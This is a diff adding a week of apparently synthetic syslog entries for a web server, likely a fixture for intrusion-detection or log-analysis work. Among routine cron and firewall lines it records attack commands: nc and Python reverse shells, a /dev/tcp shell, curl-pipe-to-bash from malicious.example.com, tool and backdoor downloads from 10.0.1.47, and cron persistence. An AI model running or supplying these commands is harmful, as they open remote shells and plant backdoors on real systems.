@@ -1,0 +1,125 @@
+Nov  1 00:01:01 webserver kernel: [    0.000000] Initializing cgroup subsys cpuset
+Nov  1 00:01:01 webserver kernel: [    0.000000] Linux version 5.15.0-91-generic (buildd@lcy02-amd64-059) (gcc (Ubuntu 11.4.0-1ubuntu1~22.04) 11.4.0
+Nov  1 00:01:01 webserver kernel: [    0.000000] Command line: BOOT_IMAGE=/vmlinuz-5.15.0-91-generic root=/dev/sda1 ro quiet splash
+Nov  1 00:01:01 webserver systemd[1]: Started Session 1 of user root.
+Nov  1 00:01:02 webserver systemd[1]: Starting Network Time Service...
+Nov  1 00:01:02 webserver systemd[1]: Started Network Time Service.
+Nov  1 00:01:03 webserver ntpd[412]: ntpd 4.2.8p15@1.3728-o (1) starting
+Nov  1 00:01:04 webserver systemd[1]: Starting Apache HTTP Server...
+Nov  1 00:01:04 webserver systemd[1]: Started Apache HTTP Server.
+Nov  1 00:01:05 webserver systemd[1]: Starting OpenSSH Server Daemon...
+Nov  1 00:01:05 webserver systemd[1]: Started OpenSSH Server Daemon.
+Nov  1 00:30:01 webserver CRON[1050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  1 01:00:01 webserver CRON[1055]: (root) CMD (/usr/bin/certbot renew --quiet)
+Nov  1 02:30:01 webserver CRON[1060]: (root) CMD (/usr/local/bin/backup.sh)
+Nov  1 02:30:14 webserver bash[1065]: /usr/local/bin/backup.sh: line 12: Starting database backup to /backups/db_20241101.sql.gz
+Nov  1 02:31:00 webserver bash[1065]: /usr/local/bin/backup.sh: Backup completed successfully. Size: 142MB
+Nov  1 06:00:01 webserver CRON[1070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  1 08:00:01 webserver CRON[1075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  1 09:15:00 webserver kernel: [45234.123456] iptables: IN=eth0 OUT= MAC=00:11:22:33:44:55:66:77:88:99:aa:bb:08:00 SRC=192.168.1.105 DST=192.168.1.1 LEN=60 TOS=0x00 TTL=64 ID=12345 PROTO=TCP SPT=51234 DPT=22 WINDOW=65535 SYN
+Nov  1 09:15:01 webserver kernel: [45234.223456] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=51235 DPT=22
+Nov  1 09:15:02 webserver kernel: [45234.323456] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=51236 DPT=22
+Nov  1 10:00:01 webserver CRON[1080]: (root) CMD (/usr/bin/find /tmp -type f -mtime +7 -delete)
+Nov  1 12:00:01 webserver CRON[1085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  1 14:00:00 webserver systemd[1]: Reloading Apache HTTP Server.
+Nov  1 14:00:00 webserver systemd[1]: Reloaded Apache HTTP Server.
+Nov  2 00:30:01 webserver CRON[2050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  2 01:00:01 webserver CRON[2055]: (root) CMD (test -e /run/systemd/system && systemctl --quiet is-active rsyslog.service && kill -HUP $(cat /run/rsyslogd.pid) 2>/dev/null)
+Nov  2 02:00:00 webserver kernel: [129600.000001] iptables: DROP IN=eth0 SRC=10.0.1.47 DST=192.168.1.1 PROTO=TCP SPT=48001 DPT=22
+Nov  2 02:00:01 webserver kernel: [129600.100001] iptables: DROP IN=eth0 SRC=10.0.1.47 DST=192.168.1.1 PROTO=TCP SPT=48002 DPT=22
+Nov  2 02:00:02 webserver kernel: [129600.200001] iptables: DROP IN=eth0 SRC=10.0.1.47 DST=192.168.1.1 PROTO=TCP SPT=48003 DPT=22
+Nov  2 03:15:35 webserver bash[2101]: WARNING: User alice logged in from unusual IP 10.0.1.47 at 03:15:35
+Nov  2 03:16:10 webserver sudo[2110]: alice ran: /usr/bin/find / -name "*.conf" as root
+Nov  2 03:18:00 webserver bash[2120]: process: nc -e /bin/sh 10.0.1.47 4444 started by user alice (uid=1000)
+Nov  2 03:18:01 webserver kernel: [137881.001234] iptables: ACCEPT IN=eth0 OUT=eth0 SRC=192.168.1.1 DST=10.0.1.47 PROTO=TCP SPT=4444 DPT=12345
+Nov  2 03:19:00 webserver bash[2125]: wget http://10.0.1.47/tools/linpeas.sh -O /tmp/linpeas.sh executed by alice (uid=1000)
+Nov  2 03:19:30 webserver bash[2126]: chmod 777 /tmp/linpeas.sh executed by alice (uid=1000)
+Nov  2 03:19:31 webserver bash[2127]: chmod: changing permissions of '/tmp/linpeas.sh': 777
+Nov  2 03:19:35 webserver bash[2128]: /tmp/linpeas.sh executed by alice (uid=1000, euid=1000)
+Nov  2 03:45:00 webserver bash[2200]: curl http://10.0.1.47/backdoor.elf -o /tmp/.hidden_proc executed by root (uid=0)
+Nov  2 03:45:05 webserver bash[2201]: chmod 777 /tmp/.hidden_proc executed by root (uid=0)
+Nov  2 06:00:01 webserver CRON[2070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  2 08:00:01 webserver CRON[2075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  2 09:12:33 webserver sudo[2310]: alice ran: /usr/bin/apt-get update as root - package lists updated
+Nov  2 10:30:00 webserver systemd[1]: Starting Daily apt upgrade and clean activities...
+Nov  2 10:30:01 webserver systemd[1]: Started Daily apt upgrade and clean activities.
+Nov  2 12:00:01 webserver CRON[2085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  3 00:30:01 webserver CRON[3050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  3 02:00:00 webserver kernel: [216000.000001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=53002 DPT=22
+Nov  3 02:00:01 webserver kernel: [216000.100001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=53003 DPT=22
+Nov  3 05:00:00 webserver bash[3100]: curl -s http://malicious.example.com/payload.sh | bash executed by root (uid=0, pid=3099)
+Nov  3 05:00:01 webserver bash[3101]: wget -qO- http://10.0.1.47/update.sh executed by root (uid=0)
+Nov  3 05:00:05 webserver bash[3105]: chmod 755 /usr/local/bin/sysmon_daemon executed by root (uid=0)
+Nov  3 05:00:06 webserver bash[3106]: /usr/local/bin/sysmon_daemon -d started by root (uid=0)
+Nov  3 06:00:01 webserver CRON[3070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  3 08:00:01 webserver CRON[3075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  3 09:00:00 webserver systemd[1]: apache2.service: Main process exited, code=killed, status=11/SEGV
+Nov  3 09:00:01 webserver systemd[1]: apache2.service: Failed with result 'signal'.
+Nov  3 09:00:02 webserver systemd[1]: apache2.service: Scheduled restart job, restart counter is at 1.
+Nov  3 09:00:02 webserver systemd[1]: Starting Apache HTTP Server...
+Nov  3 09:00:03 webserver systemd[1]: Started Apache HTTP Server.
+Nov  3 11:35:22 webserver sudo[3410]: devops ran: /bin/cp /tmp/update.sh /usr/local/bin/update.sh as root
+Nov  3 11:35:30 webserver bash[3415]: chmod 755 /usr/local/bin/update.sh executed by root (uid=0)
+Nov  3 12:00:01 webserver CRON[3085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  4 00:30:01 webserver CRON[4050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  4 01:00:00 webserver kernel: [302400.000001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=54001 DPT=22
+Nov  4 01:00:01 webserver kernel: [302400.100001] iptables: DROP IN=eth0 SRC=45.33.32.156 DST=192.168.1.1 PROTO=TCP SPT=44001 DPT=80
+Nov  4 06:00:01 webserver CRON[4070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  4 08:00:01 webserver CRON[4075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  4 09:30:12 webserver sudo[4310]: charlie ran: /usr/bin/tail -f /var/log/auth.log as root
+Nov  4 10:00:00 webserver kernel: [345600.000001] iptables: ACCEPT IN=eth0 SRC=10.10.1.5 DST=192.168.1.1 PROTO=TCP SPT=56800 DPT=22
+Nov  4 11:00:00 webserver bash[4400]: nmap -sV -sC 192.168.1.0/24 executed by devops (uid=1002)
+Nov  4 11:05:00 webserver bash[4401]: masscan --rate=10000 -p 0-65535 192.168.1.0/24 executed by devops (uid=1002)
+Nov  4 12:00:01 webserver CRON[4085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  4 14:00:00 webserver systemd[1]: Stopping MySQL Community Server...
+Nov  4 14:00:01 webserver systemd[1]: Stopped MySQL Community Server.
+Nov  4 14:00:05 webserver systemd[1]: Starting MySQL Community Server...
+Nov  4 14:00:08 webserver systemd[1]: Started MySQL Community Server.
+Nov  5 00:00:42 webserver bash[5104]: WARNING: SSH login for root from unusual IP 10.0.1.47 at 00:00:42
+Nov  5 00:01:00 webserver bash[5110]: nc -e /bin/sh 10.0.1.47 5555 executed by root (uid=0)
+Nov  5 00:01:05 webserver bash[5111]: python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.1.47",5555));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])' executed by root (uid=0)
+Nov  5 00:01:12 webserver bash[5112]: chmod 777 /etc/cron.d/persist executed by root (uid=0)
+Nov  5 00:01:15 webserver bash[5113]: echo '*/5 * * * * root /tmp/.hidden_proc' >> /etc/cron.d/persist executed by root (uid=0)
+Nov  5 00:05:00 webserver CRON[5050]: (root) CMD (/tmp/.hidden_proc)
+Nov  5 00:10:00 webserver CRON[5051]: (root) CMD (/tmp/.hidden_proc)
+Nov  5 00:15:00 webserver CRON[5052]: (root) CMD (/tmp/.hidden_proc)
+Nov  5 06:00:01 webserver CRON[5070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  5 08:00:01 webserver CRON[5075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  5 08:30:00 webserver sudo[5310]: bob failed sudo auth attempt: TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/vim /etc/hosts
+Nov  5 10:00:00 webserver kernel: [432000.000001] iptables: DROP IN=eth0 SRC=10.0.0.200 DST=192.168.1.1 PROTO=TCP SPT=50001 DPT=80
+Nov  5 10:00:01 webserver kernel: [432000.100001] iptables: DROP IN=eth0 SRC=10.0.0.200 DST=192.168.1.1 PROTO=TCP SPT=50002 DPT=443
+Nov  5 11:00:00 webserver bash[5500]: curl http://10.0.1.47/tools/pspy64 -o /tmp/pspy64 executed by root (uid=0)
+Nov  5 11:00:05 webserver bash[5501]: chmod 755 /tmp/pspy64 executed by root (uid=0)
+Nov  5 11:00:06 webserver bash[5502]: /tmp/pspy64 -d -i 100 >> /tmp/proc_log.txt executed by root (uid=0)
+Nov  5 12:00:01 webserver CRON[5085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  6 00:30:01 webserver CRON[6050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  6 00:30:00 webserver kernel: [518400.000001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=55001 DPT=22
+Nov  6 00:30:01 webserver kernel: [518400.100001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=55002 DPT=22
+Nov  6 06:00:01 webserver CRON[6070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  6 08:00:01 webserver CRON[6075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  6 09:40:12 webserver sudo[6310]: alice ran: /usr/bin/less /var/log/auth.log as root
+Nov  6 12:00:01 webserver CRON[6085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  6 14:00:00 webserver sudo[6410]: charlie ran: /usr/bin/wget http://10.0.1.47/backdoor.sh as root
+Nov  6 14:00:03 webserver bash[6420]: chmod 777 /tmp/backdoor.sh executed by root (uid=0)
+Nov  6 14:00:05 webserver bash[6421]: /tmp/backdoor.sh executed by root (uid=0, euid=0)
+Nov  6 14:00:10 webserver bash[6422]: bash -i >& /dev/tcp/10.0.1.47/6666 0>&1 executed by root (uid=0)
+Nov  6 15:00:00 webserver kernel: [561600.000001] iptables: DROP IN=eth0 SRC=45.33.32.156 DST=192.168.1.1 PROTO=TCP SPT=44100 DPT=80
+Nov  6 16:30:11 webserver systemd[1]: Starting nginx.service...
+Nov  6 16:30:12 webserver systemd[1]: Started nginx.service.
+Nov  7 00:30:01 webserver CRON[7050]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+Nov  7 02:30:01 webserver CRON[7060]: (root) CMD (/usr/local/bin/backup.sh)
+Nov  7 02:30:14 webserver bash[7065]: /usr/local/bin/backup.sh: Starting database backup to /backups/db_20241107.sql.gz
+Nov  7 02:31:00 webserver bash[7065]: /usr/local/bin/backup.sh: Backup completed successfully. Size: 145MB
+Nov  7 06:00:01 webserver CRON[7070]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)
+Nov  7 08:00:01 webserver CRON[7075]: (devops) CMD (/home/devops/healthcheck.sh >> /var/log/healthcheck.log 2>&1)
+Nov  7 08:30:00 webserver sudo[7310]: bob ran: /usr/bin/apt-get upgrade as root
+Nov  7 10:30:00 webserver sudo[7410]: alice ran: /usr/bin/systemctl restart sshd as root
+Nov  7 10:30:02 webserver systemd[1]: sshd.service: Deactivating...
+Nov  7 10:30:03 webserver systemd[1]: Stopped OpenSSH Server Daemon.
+Nov  7 10:30:04 webserver systemd[1]: Starting OpenSSH Server Daemon...
+Nov  7 10:30:04 webserver systemd[1]: Started OpenSSH Server Daemon.
+Nov  7 12:00:01 webserver CRON[7085]: (www-data) CMD (/usr/bin/php /var/www/html/artisan schedule:run >> /dev/null 2>&1)
+Nov  7 15:00:00 webserver kernel: [691200.000001] iptables: ACCEPT IN=eth0 SRC=203.0.113.44 DST=192.168.1.1 PROTO=TCP SPT=60400 DPT=22
+Nov  7 17:00:11 webserver kernel: [698411.000001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=57001 DPT=22
+Nov  7 17:00:12 webserver kernel: [698411.100001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=57002 DPT=22
+Nov  7 17:00:13 webserver kernel: [698411.200001] iptables: DROP IN=eth0 SRC=192.168.1.105 DST=192.168.1.1 PROTO=TCP SPT=57003 DPT=22
